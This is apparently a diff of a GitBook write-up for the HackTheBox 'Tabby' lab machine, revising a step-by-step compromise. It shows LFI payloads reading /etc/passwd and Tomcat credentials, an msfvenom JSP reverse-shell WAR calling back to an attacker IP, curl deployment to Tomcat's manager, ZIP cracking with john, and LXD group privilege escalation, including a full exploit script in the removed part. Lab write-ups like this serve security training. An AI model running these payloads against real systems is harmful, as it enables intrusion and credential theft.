@@ -3,6 +3,7 @@ description: >-
   Tabby HackTheBox Easy Linux machine writeup covering Local File Inclusion
   (LFI), Abusing Tomcat Virtual Host Manager, Abusing Tomcat Text-Based Manager
   - Deploy Malicious War (Curl Method), LXD Exploi
+hidden: true
 icon: linux
 layout:
   width: default
@@ -22,6 +23,8 @@ layout:
     visible: false
   actions:
     visible: true
+  anchors:
+    visible: true
 tags:
   - ctf-writeup
   - hackthebox
@@ -40,182 +43,129 @@ tags:
 
 {% embed url="https://app.hackthebox.com/machines/259" %}
 
-{% hint style="warning" %}
+{% hint style="warning" icon="cube" %}
 **Skills:**
 
 * Local File Inclusion (LFI)
-* Abusing Tomcat Virtual Host Manager
-* Abusing Tomcat Text-Based Manager - Deploy Malicious War (Curl Method)
-* LXD Exploitation (Privilege Escalation)
+* Apache Tomcat Manager deployment
+* Password reuse and LXD group abuse
 {% endhint %}
 
 ## Reconnaissance
 
-**Workspace Setup:**
-
-Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
-
-<figure><img src="../../../.gitbook/assets/image (2370).png" alt="" width="563"><figcaption></figcaption></figure>
-
-**VPN Connectivity Check**
-
-Check VPN connectivity to ensure stable communication with the target machine.
-
-<figure><img src="../../../.gitbook/assets/image (2371).png" alt="" width="563"><figcaption></figcaption></figure>
-
-**Open Port Discovery with Nmap:**
-
-Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
+Create a workspace for the machine.
 
 ```bash
-nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.10.194 -oG allPorts
+mkdir Tabby
+cd !$
+mkt
+
+settarget 10.129.5.156 Tabby
 ```
 
-<figure><img src="../../../.gitbook/assets/image (2372).png" alt="" width="563"><figcaption></figcaption></figure>
+<figure><img src="../../../.gitbook/assets/image (1077).png" alt=""><figcaption></figcaption></figure>
 
-**Open Port Analysis with extractPorts:**
-
-Use the extractPorts function to display open ports in a concise format and copy them to the clipboard.
-
-<figure><img src="../../../.gitbook/assets/{BFA1CD5D-7748-4641-9C03-DFAD8AB69D96}.png" alt="" width="563"><figcaption></figcaption></figure>
-
-**Port Version Scan with Nmap:**
-
-Use Nmap to scan service versions and save the output in the "targeted" file:
+The TTL of 64 indicates a Linux target. Add the hostname to `/etc/hosts`.
 
 ```bash
-nmap -sCV -p22,80,8080 10.10.10.194 -oN targeted
+ping 10.129.5.156
+
+nano /etc/hosts
 ```
-
-<figure><img src="../../../.gitbook/assets/image (2373).png" alt=""><figcaption></figcaption></figure>
-
-To resolve domain names into IP addresses via DNS, insert the domain name associated with its IP address into the `/etc/hosts` file.
-
-<figure><img src="../../../.gitbook/assets/{A239EF23-5885-411A-8319-EB1CD962D75B}.png" alt=""><figcaption></figcaption></figure>
-
-### **Port 80:**
-
-<figure><img src="../../../.gitbook/assets/{5686326E-9AD0-4F76-97C2-DE86DCD0540A}.png" alt=""><figcaption></figcaption></figure>
-
-**Directory search:**
-
-We use Gobuster to search directories on the site:
 
 ```bash
-gobuster dir -u http://megahosting.htb -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100
+10.129.5.156 megahosting.htb
 ```
 
-* **Results:** `assets`, `files`, and `server-status`.
+### Nmap
 
-<figure><img src="../../../.gitbook/assets/{787DADF9-C271-43C5-B964-C9BB9DF3D5D9}.png" alt=""><figcaption></figcaption></figure>
-
-Search subdomains:
+Scan all open TCP ports.
 
 ```bash
-gobuster vhost -u http://megahosting.htb -w /usr/share/SecLists/Discovery/DNS/subdomains-top1million-110000.txt -t 100 | grep -v "400"
+nmap --open -p- -sS --min-rate 5000 -vvv -n -Pn 10.129.5.156 -oG allPorts
 ```
 
-<figure><img src="../../../.gitbook/assets/image (2375).png" alt=""><figcaption></figcaption></figure>
+* 8080
+* 22
+* 80
 
-## Vulnerability LFI:
+<figure><img src="../../../.gitbook/assets/image (1078).png" alt=""><figcaption></figcaption></figure>
 
-Access the vulnerable file `new.php` via a `?file` variable in the `statement` folder.
-
-<figure><img src="../../../.gitbook/assets/image (2376).png" alt=""><figcaption></figcaption></figure>
-
-**Testing local file inclusion (LFI)**:
-
-`http://megahosting.htb/news.php?file=../../../../etc/passwd`
-
-<figure><img src="../../../.gitbook/assets/{D84773D7-856D-428F-9FDD-E64DB0DB6AA0}.png" alt=""><figcaption></figcaption></figure>
-
-* **Result:** Access to file `/etc/passwd`, revealing two users: `ash` and `root`.
-
-**Attempt to access Ash's private SSH key**:
-
-`?file=../../../../../../../home/ash/.ssh/id_rsa`
-
-* **Result:** Access denied.
-
-<figure><img src="../../../.gitbook/assets/image (2377).png" alt=""><figcaption></figcaption></figure>
-
-**Search for internal ports** via the `/proc/net/tcp` file to identify hidden services:
-
-<figure><img src="../../../.gitbook/assets/image (2378).png" alt=""><figcaption></figcaption></figure>
-
-**Search for internal ports** via the `/proc/net/tcp` file to identify hidden services:
+Scan the discovered ports for service versions and default scripts.
 
 ```bash
-curl -s -X GET "http://megahosting.htb/news.php?file=../../../../../../../proc/net/tcp" |
-awk 'NR>1 { 
-    # Take the local_address field
-    split($2, addr_port, ":");
-    
-    # Convert the address to IP format
-    hex_addr = addr_port[1];
-    ip = sprintf("%d.%d.%d.%d", 
-                 strtonum("0x" substr(hex_addr, 7, 2)), 
-                 strtonum("0x" substr(hex_addr, 5, 2)), 
-                 strtonum("0x" substr(hex_addr, 3, 2)), 
-                 strtonum("0x" substr(hex_addr, 1, 2)));
-
-    # Convert the port to decimal
-    port = strtonum("0x" addr_port[2]);
-    
-    # Print the result in IP:Port format
-    printf "%s:%d/n", ip, port;
-}'
+nmap -p22,80,8080 -sCV 10.129.5.156 -oN targeted
 ```
 
-**Result:** Discovery of internal port `34650`
+<figure><img src="../../../.gitbook/assets/image (1093).png" alt=""><figcaption></figcaption></figure>
 
-<figure><img src="../../../.gitbook/assets/image (2379).png" alt="" width="563"><figcaption></figcaption></figure>
+#### Port 80
 
-### **Tomcat Virtual Host Manager Exploitation (Port 8080)**
+<figure><img src="../../../.gitbook/assets/image (1095).png" alt=""><figcaption></figcaption></figure>
 
-**Accessing Tomcat** via port 8080 and looking for authentication information. By default, these are stored in `/etc/tomcat9/tomcat-users.xml` or `usr/share/tomcat9/etc/tomcat-users.xml`
+**Local File Inclusion**
 
-<figure><img src="../../../.gitbook/assets/image (2380).png" alt=""><figcaption></figcaption></figure>
-
-**Credentials** found:
-
-`username = tomcat`
-
-`password = $3cureP4s5w0rd123!`
-
-<figure><img src="../../../.gitbook/assets/image (2381).png" alt=""><figcaption></figcaption></figure>
-
-**Attempt to access** `/manager/html` returning 403 error.<br>
-
-<figure><img src="../../../.gitbook/assets/{277ABB6A-B0D7-4AD1-AE99-FC955717ECA7}.png" alt=""><figcaption></figcaption></figure>
-
-1. **Alternative via `/host-manager/html`**, but unable to create an application with a `.war` file.
-
-{% embed url="https://www.certilience.fr/2019/03/tomcat-exploit-variant-host-manager/" %}
-
-<figure><img src="../../../.gitbook/assets/{41962656-3540-4B34-80B9-647AA6E89572}.png" alt=""><figcaption></figcaption></figure>
-
-### **Tomcat Text-Based Manager Exploitation**
-
-**List command line applications**:
+The `news.php` `file` parameter is vulnerable to Local File Inclusion (LFI).
 
 ```bash
-curl -u 'tomcat:$3cureP4s5w0rd123!' -s -X GET "http://megahosting.htb:8080/manager/text/list"
+news.php?file=../../../../../etc/passwd
 ```
 
-<figure><img src="../../../.gitbook/assets/image (2382).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../../.gitbook/assets/image (1103).png" alt=""><figcaption></figcaption></figure>
 
-**Creating a WAR file for Reverse Shell** with `msfvenom`:
+#### Port 8080
 
-{% code overflow="wrap" fullWidth="false" %}
+<figure><img src="../../../.gitbook/assets/image (1111).png" alt=""><figcaption></figcaption></figure>
+
+Tomcat 9 is installed. Its credentials are stored in:
+
+* `/usr/share/tomcat9/etc/tomcat-users.xml`
+
+<figure><img src="../../../.gitbook/assets/image (1113).png" alt=""><figcaption></figcaption></figure>
+
+The Tomcat panel states that `CATALINA_HOME` is `/usr/share/tomcat9`.
+
+The full path is:
+
 ```bash
-msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.14.7 LPORT=443 -f war -o reverse.war
+/usr/share/tomcat9/etc/tomcat-users.xml
 ```
-{% endcode %}
 
-<figure><img src="../../../.gitbook/assets/image (2383).png" alt="" width="563"><figcaption></figcaption></figure>
+Use path traversal to retrieve the Tomcat credentials.
 
-**Deployment of the WAR file** via Curl:
+```bash
+   <user username="tomcat" password="$3cureP4s5w0rd123!" roles="admin-gui,manager-script"/>
+```
+
+<figure><img src="../../../.gitbook/assets/image (1112).png" alt=""><figcaption></figcaption></figure>
+
+Open the Tomcat Virtual Host Manager:
+
+* [http://megahosting.htb:8080/host-manager/html](http://megahosting.htb:8080/host-manager/html)
+
+The target runs Tomcat 9.0.31.
+
+Sign in with the recovered credentials.
+
+<figure><img src="../../../.gitbook/assets/image (1129).png" alt=""><figcaption></figcaption></figure>
+
+This reference describes another method for exploiting Tomcat through Host Manager.
+
+{% embed url="https://www.certilience.fr/blog/tomcat-exploit-variant-host-manager/" %}
+
+### Initial access
+
+#### Create a WAR file
+
+```bash
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.15.2 LPORT=443 -f war -o reverse.war
+```
+
+<figure><img src="../../../.gitbook/assets/image (1155).png" alt=""><figcaption></figcaption></figure>
+
+#### Deploy the WAR file
+
+Deploy the WAR file with `curl`:
 
 {% code overflow="wrap" %}
 ```bash
@@ -223,44 +173,43 @@ curl -s -u 'tomcat:$3cureP4s5w0rd123!' "http://megahosting.htb:8080/manager/text
 ```
 {% endcode %}
 
-<figure><img src="../../../.gitbook/assets/image (2384).png" alt=""><figcaption></figcaption></figure>
+#### Trigger the reverse shell
 
-**Listening for reverse shell connection**
+Listen on port `443`:
 
+{% code overflow="wrap" %}
 ```bash
-nc -nlvp 443 
+sudo nc -nlvp 443
 ```
+{% endcode %}
 
-**Reverse shell access** via URL `http://megahosting.htb:8080/reverse`.
+<figure><img src="../../../.gitbook/assets/image (1156).png" alt=""><figcaption></figcaption></figure>
 
-<figure><img src="../../../.gitbook/assets/image (2385).png" alt=""><figcaption></figcaption></figure>
+Browse to [http://megahosting.htb:8080/reverse](http://megahosting.htb:8080/reverse) to trigger the reverse shell.
 
-<figure><img src="../../../.gitbook/assets/image (2386).png" alt="" width="563"><figcaption></figcaption></figure>
+<figure><img src="../../../.gitbook/assets/image (1157).png" alt=""><figcaption></figcaption></figure>
 
-#### Terminal Handling
+#### Stabilize the TTY
 
-Once you have access to the Linux server, here are the commands to perform for terminal processing
-
+{% code overflow="wrap" %}
 ```bash
-script /dev/null -c bash
-# Ctrl+Z
-
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+# Then press Ctrl+Z.
 stty raw -echo; fg
 reset xterm
 export TERM=xterm
 export SHELL=bash
 stty rows 44 columns 184
 ```
+{% endcode %}
 
-#### Stabilize the shell for more comfortable work. <a href="#stabilize-the-shell" id="stabilize-the-shell"></a>
+### Privilege escalation
 
-## Privilege Escalation:
+#### Inspect the web directory
 
-**Exploring the `/var/www/html`** folder/ By examining the contents of this folder, we discover a folder `files` containing a save file: `16162020_backup.zip`.
+Inspect `/var/www/html`. The `files` directory contains `16162020_backup.zip`.
 
-**Transferring the `.zip` file to the local machine**
-
-To facilitate analysis, we transfer the compressed file to our local machine by starting an HTTP server with Python:
+Serve the archive from the target:
 
 ```bash
 python3 -m http.server 655
@@ -268,15 +217,19 @@ python3 -m http.server 655
 
 <figure><img src="../../../.gitbook/assets/{CF8C7E91-3503-4E8C-9C9C-EEA6AABC5318}.png" alt=""><figcaption></figcaption></figure>
 
-### Brute Force .zip File:
+Download it from your machine:
 
-**Decompression of file `.zip` - Password Bruteforce**/ The `.zip` file is password protected.
+```bash
+wget http://megahosting.htb:655/files/16162020_backup.zip
+```
 
-<figure><img src="../../../.gitbook/assets/image (1148).png" alt="" width="563"><figcaption></figcaption></figure>
+#### Crack the ZIP archive
 
-**Hash extraction with `zip2john`**:
+The ZIP archive is password-protected.
 
-So we will use zip2john to extract the hash
+<figure><img src="../../../.gitbook/assets/image (1148).png" alt=""><figcaption></figcaption></figure>
+
+Extract its hash with `zip2john`:
 
 ```bash
 zip2john 16162020_backup.zip > hash
@@ -284,135 +237,76 @@ zip2john 16162020_backup.zip > hash
 
 <figure><img src="../../../.gitbook/assets/image (1149).png" alt=""><figcaption></figcaption></figure>
 
-**Password cracking with `john`**:
+Crack the hash with `john`:
 
-<pre class="language-bash"><code class="lang-bash"><strong>john -w:/usr/share/SecLists/Passwords/Leaked-Databases/rockyou.txt hash
-</strong></code></pre>
+```bash
+john -w:/usr/share/SecLists/Passwords/Leaked-Databases/rockyou.txt hash
+```
 
-**Result**: Password found - `admin@it`.
+The recovered password is `admin@it`.
 
 <figure><img src="../../../.gitbook/assets/image (1150).png" alt=""><figcaption></figcaption></figure>
 
-**Content decompression and analysis**/ Use the password to unpack the archive:
+Use the password to extract and inspect the archive.
 
-<figure><img src="../../../.gitbook/assets/image (1151).png" alt="" width="563"><figcaption></figcaption></figure>
+<figure><img src="../../../.gitbook/assets/image (1151).png" alt=""><figcaption></figcaption></figure>
 
-Unzipping creates a `var` folder containing few useful files. However, the `admin@it` password also works for the `ash` user on the target machine.
+Extraction creates a `var` directory with few useful files. However, `admin@it` also authenticates as `ash` on the target.
 
-### Flag User.txt
+```bash
+ssh ash@megahosting.htb
+```
 
-<figure><img src="../../../.gitbook/assets/image (1152).png" alt="" width="563"><figcaption></figcaption></figure>
+#### User flag
 
-### LXD Exploitation:
+<figure><img src="../../../.gitbook/assets/image (1152).png" alt=""><figcaption></figcaption></figure>
 
-**Identify that user `ash` belongs to the `lxd` group**:
+#### Exploit LXD group membership
 
-By checking the groups to which the user `ash` belongs, we notice that he is part of the `lxd` group, which allows LXC to be exploited to obtain root privileges.
+The `ash` user belongs to the `lxd` group. This allows LXC to be abused for root access.
 
 <figure><img src="../../../.gitbook/assets/image (2387).png" alt=""><figcaption></figcaption></figure>
 
-**Downloading and preparing the exploit**:
+LXD group membership allows a privileged container to mount the host filesystem.
 
-Use `searchsploit` to obtain the exploit script for the LXC vulnerability (CVE-2020-16941)
+#### Import an Alpine image
 
-<figure><img src="../../../.gitbook/assets/{FE887AA8-8542-4A4A-A1DA-D821C4ADA147}.png" alt="" width="563"><figcaption></figcaption></figure>
-
-This script allows you to exploit the LXC vulnerability to execute commands with elevated privileges.
-
-**Exploit script content (46978.sh)**:
-
-<pre class="language-bash"><code class="lang-bash">#!/usr/bin/env bash
-
-<strong>function helpPanel(){
-</strong>  echo -e "/nUsage:"
-  echo -e "/t[-f] Filename (.tar.gz alpine file)"
-  echo -e "/t[-h] Show this help panel/n"
-  exit 1
-}
-
-function createContainer(){
-  lxc image import $filename --alias alpine &#x26;&#x26; lxd init --auto
-  echo -e "[*] Listing images.../n" &#x26;&#x26; lxc image list
-  lxc init alpine privesc -c security.privileged=true
-  lxc config device add privesc giveMeRoot disk source=/ path=/mnt/root recursive=true
-  lxc start privesc
-  lxc exec privesc sh
-  cleanup
-}
-
-function cleanup(){
-  echo -en "/n[*] Removing container..."
-  lxc stop privesc &#x26;&#x26; lxc delete privesc &#x26;&#x26; lxc image delete alpine
-  echo " [√]"
-}
-
-set -o nounset
-set -o errexit
-
-declare -i parameter_enable=0; while getopts ":f:h:" arg; do
-  case $arg in
-    f) filename=$OPTARG &#x26;&#x26; let parameter_enable+=1;;
-    h) helpPanel;;
-  esac
-done
-
-if [ $parameter_enable -ne 1 ]; then
-  helpPanel
-else
-  createContainer
-fi
-</code></pre>
-
-* The script allows us to create an LXC container with elevated privileges, which allows us to gain root access on the target machine.
-
-**Downloading Alpine image file and script:**
-
-Clone the repository containing the files necessary for exploitation and transfer them to your machine via a local HTTP server.
-
-```bash
-git clone https://github.com/saghul/lxd-alpine-builder
-```
-
-Start a local HTTP server to serve the file and script
+Build or download an Alpine LXD image on your machine. Serve the image:
 
 ```bash
 python3 -m http.server 80
 ```
 
-On your target machine, download the script and image file:
+Download and import the image on the target:
 
 ```bash
 cd /tmp
-wget http://10.10.14.7/46978.sh
 wget http://10.10.14.7/alpine-v3.13-x86_64-20210218_0139.tar.gz
+export PATH=$PATH:/snap/bin
+lxc image import alpine-v3.13-x86_64-20210218_0139.tar.gz --alias alpine
 ```
 
 <figure><img src="../../../.gitbook/assets/{1C54AE33-E047-4798-8C04-ACDA4DDA239B}.png" alt=""><figcaption></figcaption></figure>
 
-**PATH Update**:
-
-Adapt the `PATH` to ensure that LXC commands are correctly interpreted.
+Create a privileged container and mount the host root filesystem:
 
 ```bash
-export PATH=/home/jordan/.local/bin:/snap/bin:/usr/sandbox:/opt/nvim-linux64/bin:/usr/local/bin:/usr/bin:/bin:/usr/local/games:/usr/games:/usr/share/games:/usr/local/sbin:/usr/sbin:/sbin:/opt/kitty/bin:/usr/local/bin:/usr/bin:/bin:/usr/local/games:/usr/games:/home/jordan/.fzf/bin:/usr/local/bin
+lxc init alpine privesc -c security.privileged=true
+lxc config device add privesc host-root disk source=/ path=/mnt/root recursive=true
+lxc start privesc
+lxc exec privesc /bin/sh
 ```
 
-**Running the exploit script**
-
-Run the script with the downloaded Alpine image file to exploit the vulnerability and gain a root shell:
+The target root filesystem is now available at `/mnt/root`.
 
 ```bash
-./lxd.sh -f alpine-v3.13-x86_64-20210218_0139.tar.gz
+cat /mnt/root/root/root.txt
 ```
 
-<figure><img src="../../../.gitbook/assets/{40FA85B2-C6C6-42B7-BA8B-3E519C7A01F9}.png" alt="" width="563"><figcaption></figcaption></figure>
+<figure><img src="../../../.gitbook/assets/{40FA85B2-C6C6-42B7-BA8B-3E519C7A01F9}.png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (2388).png" alt=""><figcaption></figcaption></figure>
 
-To exit the container, simply go to the `/mnt/root` directory.
+#### Root flag
 
-### Flag root :)
-
-<figure><img src="../../../.gitbook/assets/image (2389).png" alt="" width="563"><figcaption></figcaption></figure>
-
-<figure><img src="../../../.gitbook/assets/{1980878D-751C-4338-8C66-69C65FFF334B}.png" alt="" width="522"><figcaption></figcaption></figure>
+<figure><img src="../../../.gitbook/assets/image (2389).png" alt=""><figcaption></figcaption></figure>
